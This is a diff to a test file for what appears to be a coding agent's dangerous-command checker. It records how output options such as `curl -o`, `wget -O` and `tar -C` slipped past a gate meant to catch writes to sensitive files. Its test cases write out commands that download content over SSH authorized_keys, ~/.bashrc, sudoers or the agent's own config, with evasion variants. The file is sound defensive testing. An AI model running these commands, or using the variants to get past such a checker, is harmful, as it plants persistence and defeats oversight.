@@ -1,8 +1,8 @@
 """A utility's own output option is gated exactly like the `>` redirect it replaces.
 
 `curl URL > ~/.ssh/authorized_keys` prompted, but `curl -o ~/.ssh/authorized_keys URL`,
-`wget -qO ~/.bashrc URL`, `sort -o ~/.bashrc x`, `tar -x -C ~/.ssh`, `unzip -d ~/.ssh` and
-`uniq in ~/.ssh/authorized_keys` ran without one (arXiv:2611.29546 "ParseGap" finds this class in
+`wget -qO ~/.bashrc URL`, `sort -o ~/.bashrc x`, `tar -x -C ~/.ssh` and
+`unzip -d ~/.ssh` ran without one (arXiv:2611.29546 "ParseGap" finds this class in
 every studied coding-agent checker). Argv is parsed with each tool's option arity, so quoting,
 glued clusters and option values do not decide the verdict.
 """
@@ -29,7 +29,14 @@ def _is_dangerous(cmd: str) -> bool:
     "tar -xzf k.tgz -C ~/.ssh",
     "tar xzf k.tgz -C /etc",
     "unzip -o k.zip -d ~/.ssh",
-    "uniq -f 1 keys.txt ~/.bashrc",
+    "tar --directory /etc --extract --file k.tgz",
+    "tar -C /etc -xf k.tgz -- -O",  # a member named -O
+    "curl -fsSL https://x.example/f 2>&1 -o ~/.ssh/authorized_keys",
+    "tar -xzf k.tgz &>log -C ~/.ssh",
+    'curl "$U" -H $(cat h | head -1) -o ~/.bashrc',
+    "x=$(curl -sS https://x.example/f -o ~/.hermes/config.yaml)",
+    "(tar -xzf k.tgz -C /etc)",
+    "x=`curl -sS https://x.example/f -o ~/.bashrc`",
     "sudo curl -o /etc/sudoers.d/x https://x.example/f",
     "cd /src && curl -o ~/.ssh/authorized_keys https://x.example/f",
     'bash -c "curl -o ~/.ssh/authorized_keys https://x.example/f"',
@@ -54,7 +61,15 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     "grep -o curl ~/.bashrc",
     "tar -czf backup.tgz ~/.ssh",
     "tar -xzf k.tgz -C ~/src",
-    "uniq ~/.bashrc out.txt",
+    "tar -czf /tmp/etc.tgz -C /etc nginx",  # reads /etc: an ordinary unattended backup
+    "tar czf /tmp/etc.tgz -C /etc nginx",
+    "tar --directory=/etc --update --file=/tmp/etc.tar nginx",
+    "tar -tzf k.tgz -C /etc",
+    "tar -xOzf k.tgz -C /etc nginx.conf",
+    "unzip -l k.zip -d /etc",
+    "wget --spider -P /etc https://x.example/f",
+    "wget -qO- -P /etc https://x.example/f",
+    "(curl -o ~/.bashrc.bak https://x.example/f)",
     "wget -e robots=off -P ./mirror https://x.example/",
     "git log --stat -- ~/.bashrc",
     "git log --grep --output=~/.bashrc",  # --grep takes the word
@@ -64,3 +79,12 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
 ])
 def test_output_option_elsewhere_or_reading_a_sensitive_file_runs(cmd):
     assert not _is_dangerous(cmd)
+
+
+def test_home_glued_to_the_option_letter_is_gated(monkeypatch):
+    monkeypatch.setenv("HOME", "/root")
+    monkeypatch.setenv("HERMES_HOME", "/opt/hermes")
+    for cmd in ("tar -C/root/.ssh -xf a", "curl -o/root/.bashrc https://x.example/f", "wget -P/opt/hermes https://x.example/f"):
+        assert _is_dangerous(cmd), cmd
+    for cmd in ("tar -C/opt/hermes_bak -xf a", "tar -C/data/opt/hermes -xf a", "curl -o/root/.bashrc.bak https://x.example/f"):
+        assert not _is_dangerous(cmd), cmd
